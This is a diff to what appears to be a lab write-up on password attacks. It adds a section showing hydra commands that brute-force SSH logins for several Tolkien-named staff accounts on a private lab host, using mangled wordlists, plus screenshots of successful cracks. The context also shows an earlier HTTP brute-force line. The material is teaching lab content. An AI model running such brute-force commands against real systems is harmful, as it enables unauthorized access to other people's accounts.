@@ -107,3 +107,24 @@ hydra -l pippin -P pippin_mangled.txt 10.0.5.21 http-get /admin/
 #### What a successful crack looks like 
 
 <img width="1124" height="176" alt="image" src="https://github.com/user-attachments/assets/35227fdd-3c55-419d-906b-c605a64cbfa8" />
+
+## Brute Forcing System Accounts
+
+We will be using hydra again for this as you can specify the service type, this time "SSH"
+
+> [!NOTE]
+The target server also has SSH login accounts for the same staff members though their names are formatted first.lastname (EX: frodo.baggins)
+
+
+```bash
+hydra -l samwise.gamgee -P samwise_mangled.txt 10.0.5.21 ssh
+hydra -l frodo.baggins -P frodo_mangled.txt 10.0.5.21 ssh
+hydra -l bilbo.baggins -P bilbo_mangled.txt 10.0.5.21 ssh
+hydra -l peregrin.took -P pippin_mangled.txt 10.0.5.21 ssh
+```
+
+### What a successful brute force looks like
+
+<img width="1115" height="241" alt="image" src="https://github.com/user-attachments/assets/e7c82014-b13b-4737-9e9e-218779afc12f" />
+
+
